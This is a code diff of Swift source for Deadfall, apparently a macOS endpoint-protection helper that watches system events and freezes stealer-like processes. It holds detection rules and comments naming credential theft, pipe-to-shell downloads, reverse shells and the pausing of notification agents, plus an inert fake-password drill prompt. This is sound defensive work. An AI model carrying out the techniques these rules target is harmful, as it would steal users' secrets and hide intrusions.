         if let b = event["btm_launch_item_remove"] as? [String: Any] {
             let item = b["item"] as? [String: Any] ?? [:]
             let what = [item["item_url"], item["app_url"], path((b["app"] as? [String: Any])?["executable"])].compactMap { $0 as? String }
-            let by = (b["instigator"] as? [String: Any]).map { Proc($0) } ?? actor
+            let by = (b["instigator"] as? NSDictionary).map { Proc($0) } ?? actor
             // Its own items, by path: the app, its program, the helper and its LaunchDaemon. Not the fire drill's fake agent,
             // which the drill takes away itself.
             let own = [cfg.app, appExe, helperPath, plistPath].filter { !$0.isEmpty }
@@ -1516,19 +1763,31 @@ extension Engine {
                             detail: "\(s.exe) tried to let \(t.name) continue behind your back. Deadfall froze it again.", freeze: s.pid != 1, target: t.exe)
             if member { v.restop = t.pid } else { v.refreeze = t.group }
             // The shell that started it: fg, or closing its Terminal window, which wakes stopped jobs to hang them up. That's
-            // you, or code that was never frozen anyway, so it stays frozen quietly and the shell is left alone.
-            if s.platform && Self.shells.contains(s.name) && s.pid == t.ppid {
+            // you, or code that was never frozen anyway, so it stays frozen quietly and the shell is left alone. A shell by its
+            // signature too: a copy of kill named zsh isn't one.
+            if s.platform && [s.name, s.tool].allSatisfy(Self.shells.contains) && s.pid == t.ppid {
                 v.severity = .low; v.freeze = false
                 v.title = "\(t.name) stays frozen"
                 v.detail = "\(s.name), the shell that started it, tried to let it continue. Decide what happens to it in Deadfall."
             }
             return (s, v)
         }
+        // Pausing the agents that show "background item added" and every notification, Deadfall's alerts too, while a login
+        // item goes in: PamStealer does. A pause only: setup scripts restart Notification Center with killall all the time.
+        if [SIGSTOP, SIGTSTP, SIGTTIN, SIGTTOU].contains(sig), t.platform, sealed(t.exe), Self.notifiers.contains(t.name),
+           s.pid != 1, !ours(s), !Self.service(s), !Self.typedByYou(s, ancestry(s.ppid)) {
+            var v = Verdict(rule: "tamper", severity: .critical, title: "\(s.name) paused your Mac's notifications",
+                            detail: "\(s.exe) paused \(t.name), so you wouldn't see what it does next, such as adding a login item, or Deadfall's alerts. Deadfall resumed it.",
+                            freeze: true, target: t.exe)
+            v.resume = t.pid
+            return (s, v)
+        }
         let toApp = isApp(t), toHelper = t.exe == selfExe || (esPID > 0 && t.pid == esPID)      // this helper's eslogger, not one you run
         guard toApp || toHelper, !Self.harmless.contains(sig), s.pid != 1, !ours(s), !applying(s, now) else { return nil }
         // Force Quit, the Dock and Activity Monitor are you. Any other Apple program gets an alert, and its script and kill
-        // tools are frozen: they say nothing about who drove them.
-        let apple = s.platform && !Self.driverTools.contains(s.name)
+        // tools are frozen: they say nothing about who drove them. Known by signature as well as name: a copy of kill keeps
+        // Apple's signature under any name, and pkill saved as pgrep still kills.
+        let apple = s.platform && ![s.name, s.tool].contains(where: Self.driverTools.contains)
         if toApp && s.platform && Self.you.contains(s.exe) { return nil }
         let stop = [SIGSTOP, SIGTSTP, SIGTTIN, SIGTTOU].contains(sig)
         // Apple's own services stopping the helper get an alert: freezing one of them could hang the Mac.
@@ -1537,6 +1796,22 @@ extension Engine {
                         freeze: !apple, target: t.exe)
         if stop { v.resume = t.pid }
         return (s, v)
+    }
+
+    /// The fire drill's fake password prompt: wrapped in `if false`, it drives nothing. Run by the drill, it doesn't make
+    /// Apple's apps suspect: it did, and the next ten minutes froze Safari and Passwords reading your keychain. Only these
+    /// exact arguments: the drill can be started under any name, so anything else it runs counts like anyone's.
+    static let drillPrompt = ["/usr/bin/osascript", "-e", "if false then display dialog \"Deadfall drill\" default answer \"\" with hidden answer"]
+
+    /// Whether starting it makes Apple's apps suspect for ten minutes (`appleService`): osascript or a script host can drive them.
+    static func taints(_ t: Proc, args: [String]?, byDrill: Bool) -> Bool {
+        (t.tool == "osascript" || scriptHost(t)) && !(byDrill && t.tool == "osascript" && args == drillPrompt)
+    }
+
+    /// The fire drill in Deadfall's locked app.
+    func drill(_ p: Proc) -> Bool {
+        p.signingID == "local.deadfall.drill" && cfg.app.hasPrefix("/Applications/") && p.exe == cfg.app + "/Contents/Resources/deadfall-drill"
+            && [cfg.app, cfg.app + "/Contents", cfg.app + "/Contents/Resources", p.exe].allSatisfy(rootOnly)
     }
 
     /// Deadfall's own code: this helper, or the installed app while only root can change it. Not its team: on a Mac where
@@ -1628,7 +1903,7 @@ final class WriteWatch {
         [0x50, 0x4B], [0x1F, 0x8B], [0x89, 0x50, 0x4E, 0x47], [0xFF, 0xD8, 0xFF], [0x37, 0x7A, 0xBC, 0xAF],
         [0xFD, 0x37, 0x7A, 0x58, 0x5A], [0x28, 0xB5, 0x2F, 0xFD], [0x1A, 0x45, 0xDF, 0xA3], [0x49, 0x49, 0x2A, 0x00],
         [0x4D, 0x4D, 0x00, 0x2A], [0xCF, 0xFA, 0xED, 0xFE], [0xCA, 0xFE, 0xBA, 0xBE],
-    ] + ["%PDF", "GIF8", "RIFF", "OggS", "fLaC", "ID3", "Rar!", "BZh", "bplist", "SQLite format 3", "encrcdsa", "8BPS", "wOF"]
+    ] + ["%PDF", "GIF8", "RIFF", "OggS", "fLaC", "ID3", "Rar!", "BZh", "bplist", "SQLite format 3", "encrcdsa", "8BPS", "wOF", "xar!"]
         .map { Array($0.utf8) }
 
     private var seen: [Int32: [String: Date]] = [:]
@@ -1642,7 +1917,7 @@ final class WriteWatch {
         return files.count
     }
 
-    func forget(_ pid: Int32) { seen[pid] = nil }
+    func take(_ pid: Int32) -> [String] { (seen.removeValue(forKey: pid) ?? [:]).keys.sorted() }
 
     static func looksEncrypted(_ path: String) -> Bool {
         let fd = Darwin.open(path, O_RDONLY | O_NOFOLLOW | O_NONBLOCK | O_CLOEXEC)
@@ -1674,6 +1949,8 @@ final class WriteWatch {
             return n > 0 && n <= 512 && 30 + n <= b.count && b[30..<(30 + n)].allSatisfy { $0 >= 0x20 && $0 != 0x7F }
         }
         if b.starts(with: [0x89, 0x50, 0x4E, 0x47]) { return b.count > 16 && Array(b[12..<16]) == Array("IHDR".utf8) }
+        // An installer package (xar): a 28-byte version 1 header, then its zlib-packed table of contents.
+        if b.starts(with: Array("xar!".utf8)) { return b.count > 29 && Array(b[4..<8]) == [0, 0x1C, 0, 1] && b[28] == 0x78 }
         return true
     }
 
@@ -1703,14 +1980,23 @@ let finderPath = "/System/Library/CoreServices/Finder.app/Contents/MacOS/Finder"
 let appleProtected: Set<String> = ["Finder", "Dock", "WindowServer", "loginwindow", "SystemUIServer", "launchd", "kernel_task", "Terminal"]
 let terminals: Set<String> = ["iTerm2", "Ghostty", "ghostty", "Warp", "stable"]
 
-/// What Deadfall never freezes: macOS's desktop and Terminal, third-party terminals, and this helper and its eslogger.
-/// Apple's names count only for Apple's own binaries and a terminal needs a real developer signature,
-/// so a /tmp/Terminal or a program named eslogger is frozen like anything else.
+/// What Deadfall never freezes: macOS's desktop and Terminal, third-party terminals, this helper and its eslogger, and
+/// Deadfall's own app. Apple's names count only for Apple's own binaries on the sealed system and a terminal needs a real
+/// developer signature, so a /tmp/Terminal, a copy of kill saved as Dock, or a program named eslogger is frozen like anything else.
 func isProtected(_ p: Proc) -> Bool {
-    if p.exe == selfExe || p.exe == "/usr/bin/eslogger" { return true }
-    if appleProtected.contains(p.name) { return p.platform }
+    if p.exe == selfExe || p.exe == "/usr/bin/eslogger" || isOwnApp(p.exe) { return true }
+    if appleProtected.contains(p.name) { return p.platform && sealed(p.exe) }
     if terminals.contains(p.name) { return !p.teamID.isEmpty && signer(p.exe) == p.teamID }
     return false
+}
+
+/// Deadfall's app in Applications, with every folder down to it root's: freezing it silences your alerts, and a catch of
+/// something it started (the fire drill, a program in the cage) would otherwise climb to it as the parent. Signed ad hoc,
+/// it looks like any program with no developer, which is what the climb stops. A copy anywhere else is anybody's.
+func isOwnApp(_ exe: String, app: String = cfg.app,
+              locked: (String) -> Bool = { var st = stat(); return lstat($0, &st) == 0 && st.st_uid == 0 && st.st_mode & 0o022 == 0 && !hasACL($0) }) -> Bool {
+    app.hasPrefix("/Applications/") && exe == app + "/Contents/MacOS/Deadfall"
+        && [app, app + "/Contents", app + "/Contents/MacOS", exe].allSatisfy(locked)
 }
 
 func pids(named name: String) -> [Int32] {
@@ -1727,8 +2013,10 @@ var frozenProcs: [Int32: Int64] = [:]
 /// After a restart (applying settings, or a crash): catches an earlier run froze that are still paused, so letting them
 /// go behind your back is still caught. While the program caught is still there and paused, under the same group, or,
 /// for a group, while members that started before the catch are: the program caught may have deleted itself or ended.
-func restoreFrozenGroups(from log: String = incidentsPath) {
+func restoreFrozenGroups(from log: String = incidentsPath, live: () -> [Kin] = liveProcesses) {
     guard let text = try? String(contentsOfFile: log, encoding: .utf8) else { return }
+    // Read once: once per catch whose program is gone kept protection off for 20 seconds at every start after 10,000 catches.
+    lazy var running = live()
     for line in text.split(separator: "\n") where line.contains("\"frozen\"") {
         guard let d = (try? JSONSerialization.jsonObject(with: Data(line.utf8))) as? [String: Any],
               d["action"] as? String == "frozen", let scope = d["scope"] as? String, scope == "group" || scope == "process",
@@ -1736,7 +2024,7 @@ func restoreFrozenGroups(from log: String = incidentsPath) {
               g > 1 else { continue }
         let caught = (scope == "process" || getpgid(pid) == g) && stillFrozen(pid) && execPath(pid) == d["exe"] as? String
         let at = (d["time"] as? String).flatMap(iso.date(from:)).map { Int64($0.timeIntervalSince1970 * 1e6) } ?? 0
-        guard caught || (scope == "group" && liveProcesses().contains { $0.group == g && $0.start < at && stillFrozen($0.pid) }) else { continue }
+        guard caught || (scope == "group" && running.contains { $0.group == g && $0.start < at && stillFrozen($0.pid) }) else { continue }
         if scope == "group" { frozenGroups[g] = execPath(g) } else if let start = kinAt(pid)?.start { frozenProcs[pid] = start }
         restoreFamily(d, g)
     }
@@ -1759,11 +2047,13 @@ func ownGroup(_ members: [Kin], uid: uid_t, app: String, user: (Int32) -> uid_t?
 
 /// Freezes the offender. Returns (froze, id, scope) where scope is "group" or "process".
 /// `orGroup`: if it already exited, as /bin/kill does right after sending its signal, freeze the group it ran in.
-func freeze(_ p: Proc, orGroup: Bool = false) -> (Bool, Int32, String) {
+/// `account`: whose that group must be then, as the program can't be asked: the Mac's user (the self-test's own, in it).
+func freeze(_ p: Proc, orGroup: Bool = false, account: uid_t = cfg.uid, scripts: () -> [Int32] = { pids(named: "osascript") }) -> (Bool, Int32, String) {
     if p.exe == finderPath && p.platform {
-        // AppleScript drives Finder to grab files; freeze the scripts, not the desktop.
+        // AppleScript drives Finder to grab files; freeze the scripts, not the desktop. Each one as any catch is: an app
+        // that ran osascript with system() shares its group with it, and only the script is stopped then.
         var any = false
-        for s in pids(named: "osascript") { let g = getpgid(s); if g > 1, killpg(g, SIGSTOP) == 0 { any = true; frozenGroups[g] = execPath(g) } }
+        for s in scripts() where freeze(Proc(pid: s, exe: execPath(s), platform: true)).0 { any = true }
         return (any, 0, "scripts")
     }
     guard p.pid > 1, !isProtected(p) else { return (false, p.pid, "process") }
@@ -1773,8 +2063,11 @@ func freeze(_ p: Proc, orGroup: Bool = false) -> (Bool, Int32, String) {
     guard alive || (orGroup && p.group > 1) else { return (false, p.pid, "process") }
     let group = alive ? getpgid(p.pid) : p.group
     guard group > 1, group != getpgrp() else { return (false, p.pid, "process") }
+    // Gone, and its group's number now leads a program that started after it: the number was given out again. Not just a
+    // group whose first program is gone too: macOS never hands out a number a live group still has.
+    if !alive, let s = p.start, let lead = kinAt(group), lead.start > s { return (false, p.pid, "process") }
     let members = liveProcesses().filter { $0.group == group }.map { k -> Kin in var k = k; k.exe = execPath(k.pid); return k }
-    let uid = (alive ? realUser(p.pid) : nil) ?? cfg.uid
+    let uid = (alive ? realUser(p.pid) : nil) ?? account
     // Shares a group with something we must not stop, or that isn't its to have stopped: just it, then its family.
     if isProtected(procAt(group)) || !ownGroup(members, uid: uid, app: cfg.app + "/Contents/MacOS/Deadfall") {
         guard alive, kill(p.pid, SIGSTOP) == 0 else { return (false, p.pid, "process") }
@@ -1794,7 +2087,7 @@ let climbRules: Set<String> = ["decoy", "guarded-file", "browser-credentials", "
 
 /// What started a caught tool, when it's a script or a program with no developer of the same account, outside the group
 /// that was just frozen: a stealer that moves each helper into a group of its own (setsid) would otherwise go on and
-/// start the next one. Up to three steps, and never past a terminal (you), an app with a developer's signature, one of
+/// start the next one. Up to three steps, and never past a terminal (you), an app with a developer's signature (not a signed interpreter), one of
 /// macOS's own programs that isn't a shell or tool, launchd, or anything Deadfall never freezes.
 func freezeAbove(_ p: Proc, group: Int32, uid: uid_t) -> [Kin] {
     var out: [Kin] = [], pid = p.ppid
@@ -1810,8 +2103,9 @@ func freezeAbove(_ p: Proc, group: Int32, uid: uid_t) -> [Kin] {
     return out
 }
 /// A shell or one of Apple's tools a script drives, or a program with no developer's signature: what a stealer runs as.
+/// Or a signed interpreter, python.org's Python or Node: its signature says nothing about the script it runs.
 func climbs(_ a: Proc) -> Bool {
-    a.platform ? sealed(a.exe) && (Engine.shells.contains(a.tool) || Engine.stealerTools.contains(a.tool)) : a.teamID.isEmpty
+    a.platform ? sealed(a.exe) && (Engine.shells.contains(a.tool) || Engine.stealerTools.contains(a.tool)) : a.teamID.isEmpty || Engine.interpreter(a)
 }
 /// Whether a process has a terminal: then it's in your session at a prompt, not a script launchd started.
 func hasTTY(_ pid: Int32) -> Bool {
@@ -1859,10 +2153,10 @@ func privatize(_ path: String, uid: uid_t) {
 
 /// Why Deadfall can't do its job right now, for the app to show: the catch log can't be written, or events were dropped.
 let problemLock = NSLock()
-var recordProblem = "", streamProblem = ""
+var recordProblem = "", streamProblem = "", preventionProblem = ""
 func problems() -> String? {
     problemLock.lock(); defer { problemLock.unlock() }
-    let p = [recordProblem, streamProblem].filter { !$0.isEmpty }.joined(separator: " ")
+    let p = [recordProblem, streamProblem, preventionProblem].filter { !$0.isEmpty }.joined(separator: " ")
     return p.isEmpty ? nil : p
 }
 
@@ -1909,8 +2203,16 @@ func appProblem(_ cfg: Config) -> String? {
 var warnedReplaced = false
 
 /// Brings Deadfall forward, by its path, and only once it checks out: LaunchServices could pick a look-alike by bundle ID.
-func surfaceApp(_ cfg: Config) {
-    var args = ["asuser", String(consoleUID(cfg.uid)), "/usr/bin/open"]
+/// `activate`: bring it to the front, for an attack on Deadfall itself. Otherwise it's started in the background if it isn't
+/// running, and left where it is if it is: it shows the catch itself, and coming forward took the screen from what you were doing.
+func surfaceApp(_ cfg: Config, activate: Bool = true) {
+    let uid = consoleUID(cfg.uid), exe = cfg.app + "/Contents/MacOS/Deadfall"
+    // Even `open -g` sends a running app a reopen, which brings back a window you closed. Only yours, from the app root
+    // keeps, and not paused, counts: another account's, a look-alike or a frozen one doesn't show you the catch.
+    // Limit: a copy started suspended (posix_spawn's START_SUSPENDED) looks running; killing the app is a tamper catch,
+    // which always opens it.
+    if !activate, isOwnApp(exe), pids(named: "Deadfall").contains(where: { execPath($0) == exe && kinAt($0)?.uid == uid && !stillFrozen($0) }) { return }
+    var args = ["asuser", String(uid), "/usr/bin/open"] + (activate ? [] : ["-g"])
     if cfg.app.isEmpty {
         args += ["-b", cfg.bundle]                              // installed before the helper knew the app's path
     } else if !cfg.app.hasPrefix("/Applications/") || appProblem(cfg) == nil {
@@ -1936,15 +2238,20 @@ func responseMode(_ cfg: Config, _ now: Date = Date()) -> String {
 func end(_ scope: String, _ id: Int32) {
     switch scope {
     case "group": killpg(id, SIGKILL)
-    case "scripts": for s in pids(named: "osascript") { let g = getpgid(s); if g > 1 { killpg(g, SIGKILL) } }
+    case "scripts":                                     // only the scripts freeze() stopped: a group it froze, or the script alone
+        for s in pids(named: "osascript") { let g = getpgid(s); if frozenGroups[g] != nil { killpg(g, SIGKILL) } else if frozenProcs[s] != nil { kill(s, SIGKILL) } }
     default: kill(id, SIGKILL)
     }
     settle(id, SIGKILL)
 }
 
-/// An event a program made just before its group was frozen, read after: it's stopped already. One that joined a frozen
-/// group afterwards (setpgid) is still running, so it's caught in full.
-func repeatCatch(_ pid: Int32) -> Bool { stillFrozen(pid) && frozenGroups[getpgid(pid)] != nil }
+/// An event a program made just before its group was frozen, read after: it's stopped already, or it's gone and its group
+/// is still held, as each cat of a stealer's burst of copies is. One that joined a frozen group afterwards (setpgid) is
+/// still running, so it's caught in full.
+func repeatCatch(_ pid: Int32, group: Int32 = 0, start: Int64? = nil) -> Bool {
+    stillFrozen(pid) ? frozenGroups[getpgid(pid)] != nil
+        : group > 1 && start != nil && kinAt(pid)?.start != start && frozenGroups[group] != nil && stillHeld("group", group)
+}
 
 /// Whether a catch is still frozen. A group's by anything left in it: the program it's numbered after may have exited
 /// before the freeze, as curl does in `curl … | bash`.
@@ -1979,7 +2286,7 @@ func recordAlert(_ title: String, _ detail: String, exe: String = "") {
 
 func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     var froze = false, id = p.pid, scope = "process"
-    let repeatHit = repeatCatch(p.pid)
+    let repeatHit = repeatCatch(p.pid, group: p.group, start: p.start)
     if v.refreeze > 1 { killpg(v.refreeze, SIGSTOP) }
     if v.restop > 1 { kill(v.restop, SIGSTOP) }
     if v.rule == "tamper" {
@@ -1988,7 +2295,8 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     }
     if v.resume > 1 { kill(v.resume, SIGCONT) }
     let mode = responseMode(cfg)
-    if v.freeze && mode != "alert" { (froze, id, scope) = freeze(p, orGroup: v.rule == "tamper" || v.rule == "ransomware") }
+    // A tool someone drives (cat copying your keychain, dscl testing a password) is often gone before the freeze: its group.
+    if v.freeze && mode != "alert" { (froze, id, scope) = freeze(p, orGroup: climbRules.contains(v.rule)) }
     // What it set loose, and on a theft what it was packing: before anything slower, while the window is shortest.
     var kin: [Kin] = [], held: [Held] = []
     // A repeat catch of a group already frozen (events it made just before the freeze, read after it) adds nothing: its
@@ -2021,6 +2329,7 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
         "exe": p.exe, "team": p.teamID, "platform": p.platform, "target": v.target, "action": action,
         "did": Engine.did[v.rule] ?? v.title, "chain": story.chain,
     ]
+    if let affected = v.affected { fields["affected"] = affected }
     if let r = story.responsible { fields["responsible"] = r }
     if !kin.isEmpty { fields["family"] = kin.map(\.record) }
     if !held.isEmpty { fields["held"] = held.map(\.record) }
@@ -2053,7 +2362,7 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     }
     if (v.severity == .critical || v.severity == .high) && !repeatHit {
         // After a tamper, give a killed app a second to be gone, or open would only find the dying one.
-        if v.rule == "tamper" { DispatchQueue.global().asyncAfter(deadline: .now() + 1) { surfaceApp(cfg) } } else { surfaceApp(cfg) }
+        if v.rule == "tamper" { DispatchQueue.global().asyncAfter(deadline: .now() + 1) { surfaceApp(cfg) } } else { surfaceApp(cfg, activate: false) }
     }
 }
 
@@ -2074,9 +2383,9 @@ extension Engine {
         "archive-upload": "started uploading a packed archive from a temporary folder",
         "ransomware": "rewrote many of your files with scrambled data within seconds",
         "crypto-miner": "started mining cryptocurrency",
-        "hidden-home-binary": "ran a hidden, unsigned program from your home folder",
+        "hidden-home-binary": "ran a hidden program or script from your home folder or a shared one",
         "pipe-to-shell": "downloaded a script and ran it straight away",
-        "unsigned-temp": "ran an unsigned program from a folder any program can write to",
+        "unsigned-temp": "ran an unsigned program or a script from a folder any program can write to",
         "terminal-killed": "closed Terminal from a script",
         "gatekeeper-off": "tried to turn off Gatekeeper",
         "gatekeeper-override": "was opened after macOS warned it couldn't be checked",
@@ -2089,11 +2398,12 @@ extension Engine {
         "disk-image-script": "ran a script straight from a downloaded disk image",
         "loader": "downloaded a script or program and ran it straight away",
         "backup-wipe": "tried to delete or switch off your Time Machine backups",
-        "permission": "was given a powerful permission, such as Full Disk Access or Screen Recording",
+        "permission": "was given a powerful permission, such as Full Disk Access or Screen Recording, or wiped the ones you chose",
         "startup-changed": "changed a place your Mac runs things from: at login, in every new Terminal window, or in Git or an AI tool",
         "backdoor-access": "opened a way into this Mac: a login key, a sudo rule or a password module",
         "traffic-hijack": "changed where this Mac's web traffic goes, or which certificates it trusts",
         "script-editor": "downloaded something from a script run in Script Editor",
+        "reverse-shell": "connected a shell to another computer, for someone there to type commands on this Mac",
         "wallet-changed": "changed the files of a crypto wallet app",
     ]
 }
@@ -2277,16 +2587,18 @@ func storyline(_ p: Proc) -> (chain: [[String: Any]], responsible: [String: Any]
     return (out.reversed(), r)
 }
 
-/// Held while a storyline is being read, so only one runs at a time and one that's stuck isn't queued behind.
-let storyFree = DispatchSemaphore(value: 1)
+/// Held while a storyline is being read, so only one runs at a time and one that's stuck isn't queued behind. The look
+/// for staged files has its own: one that ran long cost the catch its storyline. So do the reads a rule makes as an exec is
+/// judged (the script osascript was handed, the folder a browser is told to use): a file there can sit on a stalled disk.
+let storyFree = DispatchSemaphore(value: 1), stageFree = DispatchSemaphore(value: 1), scriptFree = DispatchSemaphore(value: 1)
 
 /// Runs `work` off the event loop and waits `within` seconds for it; nil when it takes longer, or when the one before
 /// it is still stuck (on a network disk that stopped answering, say). The event loop must always go on to the next event.
-func bounded<T>(_ within: TimeInterval, _ work: @escaping () -> T) -> T? {
-    guard storyFree.wait(timeout: .now()) == .success else { return nil }
+func bounded<T>(_ within: TimeInterval, gate: DispatchSemaphore = storyFree, _ work: @escaping () -> T) -> T? {
+    guard gate.wait(timeout: .now()) == .success else { return nil }
     let done = DispatchSemaphore(value: 0)
     var out: T?
-    DispatchQueue.global().async { out = work(); storyFree.signal(); done.signal() }
+    DispatchQueue.global().async { out = work(); gate.signal(); done.signal() }
     return done.wait(timeout: .now() + within) == .success ? out : nil
 }
 
@@ -2348,6 +2660,12 @@ struct Needles {
 }
 
 func interesting(_ line: UnsafePointer<CChar>, _ len: Int, _ needles: Needles) -> Bool { needles.any(line, len) }
+
+/// Whether a string holds another, byte for byte: Foundation's contains took a quarter of a second on a megabyte command line.
+func has(_ s: String, _ part: String) -> Bool {
+    var s = s, part = part
+    return s.withUTF8 { h in part.withUTF8 { n in h.count >= n.count && (n.isEmpty || memmem(h.baseAddress!, h.count, n.baseAddress!, n.count) != nil) } }
+}
 
 /// Close events matter only when they land in the user's folders; changes, only in startup places, wallet apps and permission
 /// records, and only when something was written: a close that wrote nothing isn't one.
@@ -2424,6 +2742,12 @@ func run(_ cfg: Config) -> Never {
     let archives = ((try? FileManager.default.contentsOfDirectory(atPath: supportDir)) ?? []).filter { $0.hasPrefix("incidents-") }.map { supportDir + "/" + $0 }
     for f in [incidentsPath, rootSettingsPath, "/Library/Logs/deadfalld.log"] + archives { privatize(f, uid: cfg.uid) }
 
+    #if DEADFALL_ES
+    let issue = NativeAccess.start(cfg)
+    problemLock.withLock { preventionProblem = issue }
+    #else
+    if !cfg.prevent.isEmpty { preventionProblem = "This helper has no native access authorization. Monitoring continues." }
+    #endif
     let es = Process()
     es.executableURL = URL(fileURLWithPath: "/usr/bin/eslogger")
     es.arguments = watchedEvents
@@ -2437,7 +2761,7 @@ func run(_ cfg: Config) -> Never {
     DispatchQueue.global().async {
         errText = String(decoding: err.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
     }
-    DispatchQueue.global().asyncAfter(deadline: .now() + 3) { if es.isRunning { writeStatus("running", appProblem(cfg) ?? "") } }
+    DispatchQueue.global().asyncAfter(deadline: .now() + 3) { if es.isRunning { writeStatus("running", problems() ?? appProblem(cfg) ?? "") } }
 
     // A heartbeat: the app counts protection as on only while this is fresh, so a helper that was killed, paused or
     // booted out can't leave "running" behind. It also wakes eslogger if something paused it, which blinds Deadfall silently,
@@ -2465,6 +2789,13 @@ func run(_ cfg: Config) -> Never {
             kill(pid, SIGCONT)
             recordAlert("Something paused Deadfall", "While it was paused, Deadfall couldn't alert you. Deadfall resumed it.", exe: engine.appExe)
         }
+        // macOS's notification agents, paused by a way the event stream didn't show: they carry Deadfall's alerts too.
+        for name in Engine.notifiers {
+            for pid in pids(named: name) where sealed(execPath(pid)) && stillFrozen(pid) {
+                kill(pid, SIGCONT)
+                recordAlert("Something paused your Mac's notifications", "While \(name) was paused, you couldn't see notifications, Deadfall's included, or macOS's notice of a new login item. Deadfall resumed it.", exe: execPath(pid))
+            }
+        }
     }
     beat.resume()
     liveSources.append(beat)
@@ -2488,45 +2819,48 @@ func run(_ cfg: Config) -> Never {
     while true {
         let n = getline(&buf, &cap, fp)
         if n < 0 { break }
-        // macOS numbers every event it sends; a gap is events it dropped because they came faster than they were read.
-        // Flooding the Mac with events to hide one in the gap is a way around any watcher: say when it happens.
-        if let line = buf, let seq = seqNum(line, n) {
-            if lastSeq > 0, seq > lastSeq + 1 { dropped += seq - lastSeq - 1 }
-            lastSeq = seq
-        }
-        // Limit: runs between events, which never stop for long on a Mac; a timer would need the engine on its own queue.
-        if -recheck.timeIntervalSinceNow > 30 {
-            recheck = Date()
-            if dropped > 100 { quietSince = recheck }
-            let behind = dropped > 100 ? "macOS dropped \(dropped) events in the last half minute because they came faster than Deadfall could read them; anything in them went unseen." : ""
-            if dropped > 5_000, recheck.timeIntervalSince(warnedDrops) > 3600 {
-                warnedDrops = recheck
-                recordAlert("Deadfall missed events", behind + " A flood of events can be a way to hide something in the gap.", exe: "/usr/bin/eslogger")
+        // Each event's objects go with it: the loop never returns to a run loop that would free them.
+        autoreleasepool {
+            // macOS numbers every event it sends; a gap is events it dropped because they came faster than they were read.
+            // Flooding the Mac with events to hide one in the gap is a way around any watcher: say when it happens.
+            if let line = buf, let seq = seqNum(line, n) {
+                if lastSeq > 0, seq > lastSeq + 1 { dropped += seq - lastSeq - 1 }
+                lastSeq = seq
             }
-            problemLock.lock()
-            let was = streamProblem
-            if !behind.isEmpty { streamProblem = behind } else if recheck.timeIntervalSince(quietSince) > 600 { streamProblem = "" }
-            let changed = was != streamProblem
-            problemLock.unlock()
-            if changed { writeStatus("running", problems() ?? appProblem(cfg) ?? "") }
-            dropped = 0
-            for v in engine.recheck(now: recheck) { respond(cfg, Proc(pid: 0, exe: ""), v) }
-            lineage.prune(now: recheck.timeIntervalSince1970)
-            cageGroups = cageGroups.filter { killpg($0, 0) == 0 || errno == EPERM }
+            // Limit: runs between events, which never stop for long on a Mac; a timer would need the engine on its own queue.
+            if -recheck.timeIntervalSinceNow > 30 {
+                recheck = Date()
+                if dropped > 100 { quietSince = recheck }
+                let behind = dropped > 100 ? "macOS dropped \(dropped) events in the last half minute because they came faster than Deadfall could read them; anything in them went unseen." : ""
+                if dropped > 5_000, recheck.timeIntervalSince(warnedDrops) > 3600 {
+                    warnedDrops = recheck
+                    recordAlert("Deadfall missed events", behind + " A flood of events can be a way to hide something in the gap.", exe: "/usr/bin/eslogger")
+                }
+                problemLock.lock()
+                let was = streamProblem
+                if !behind.isEmpty { streamProblem = behind } else if recheck.timeIntervalSince(quietSince) > 600 { streamProblem = "" }
+                let changed = was != streamProblem
+                problemLock.unlock()
+                if changed { writeStatus("running", problems() ?? appProblem(cfg) ?? "") }
+                dropped = 0
+                for v in engine.recheck(now: recheck) { respond(cfg, Proc(pid: 0, exe: ""), v) }
+                lineage.prune(now: recheck.timeIntervalSince1970)
+                cageGroups = cageGroups.filter { killpg($0, 0) == 0 || errno == EPERM }
+            }
+            guard let line = buf, worthReading(line, n, pats, writePats) else { return }
+            loopLock.lock(); busySince = Date().timeIntervalSince1970; loopLock.unlock()
+            defer { loopLock.lock(); busySince = 0; loopLock.unlock() }
+            if interesting(line, n, btmPats) { refreshStartup(cfg, after: 5) }
+            let data = Data(bytes: line, count: n)
+            guard let msg = (try? JSONSerialization.jsonObject(with: data)) as? [String: Any] else { return }
+            if let born = lineage.note(msg) { adopt(born, now: Date().timeIntervalSince1970) }
+            guard let (proc, verdict) = engine.evaluate(msg), proc.pid != getpid(), proc.pid != es.processIdentifier else { return }
+            // The Startup page reads cron tables, at jobs and login hooks from the helper's dump: the alert points there.
+            if verdict.rule == "startup-changed", Engine.cronRoots.contains(where: verdict.target.hasPrefix) || Engine.hookFiles.contains(verdict.target) {
+                refreshStartup(cfg, after: 2)
+            }
+            respond(cfg, proc, verdict)
         }
-        guard let line = buf, worthReading(line, n, pats, writePats) else { continue }
-        loopLock.lock(); busySince = Date().timeIntervalSince1970; loopLock.unlock()
-        defer { loopLock.lock(); busySince = 0; loopLock.unlock() }
-        if interesting(line, n, btmPats) { refreshStartup(cfg, after: 5) }
-        let data = Data(bytes: line, count: n)
-        guard let msg = (try? JSONSerialization.jsonObject(with: data)) as? [String: Any] else { continue }
-        if let born = lineage.note(msg) { adopt(born, now: Date().timeIntervalSince1970) }
-        guard let (proc, verdict) = engine.evaluate(msg), proc.pid != getpid(), proc.pid != es.processIdentifier else { continue }
-        // The Startup page reads cron tables, at jobs and login hooks from the helper's dump: the alert points there.
-        if verdict.rule == "startup-changed", Engine.cronRoots.contains(where: verdict.target.hasPrefix) || Engine.hookFiles.contains(verdict.target) {
-            refreshStartup(cfg, after: 2)
-        }
-        respond(cfg, proc, verdict)
     }
 
     es.waitUntilExit()
@@ -2567,6 +2901,14 @@ func selftest() -> Never {
     precondition(open("/tmp/mdworker", "/Users/u/.aws/credentials")?.rule == "decoy", "indexer name outside the sealed volume is not trusted")
     precondition(open("/System/Library/PrivateFrameworks/CloudDocsDaemon.framework/Versions/A/Support/bird", "/Users/u/.aws/credentials", platform: true) == nil,
                  "iCloud Drive syncing bait you placed in Documents isn't a theft")
+    func scanned(es: Bool, euid: Int) -> Bool? {
+        noted(e.evaluate(["process": ["audit_token": ["pid": 4242, "euid": euid], "executable": ["path": "/Library/Application Support/Vendor/scand"], "team_id": "VENDOR1234",
+                                      "is_es_client": es, "ppid": 1], "event": ["open": ["fflag": 1, "file": ["path": "/Users/u/.aws/credentials"]]]])?.1)?.freeze
+    }
+    precondition(scanned(es: true, euid: 0) == false && scanned(es: false, euid: 0) == true && scanned(es: true, euid: 501) == true,
